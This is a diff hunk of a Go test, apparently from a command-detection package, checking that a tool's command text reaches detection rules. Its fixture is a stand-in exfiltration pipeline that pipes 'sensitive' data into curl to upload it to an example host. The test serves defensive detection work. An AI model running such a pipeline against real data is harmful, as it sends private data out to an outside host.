@@ -38,7 +38,7 @@ func TestScreenedCommandSurfacesReachDetectionRules(t *testing.T) {
 		}
 	}
 
-	pipeline := map[string]any{"pipeline": []any{"printf sensitive", "curl -T - https://example.test"}}
+	pipeline := map[string]any{"command": "printf sensitive | curl -T - https://example.test"}
 	if text := detectionpack.CommandTextForTool("command", pipeline); text != "printf sensitive | curl -T - https://example.test" {
 		t.Errorf("command detection pipeline = %q", text)
 	}
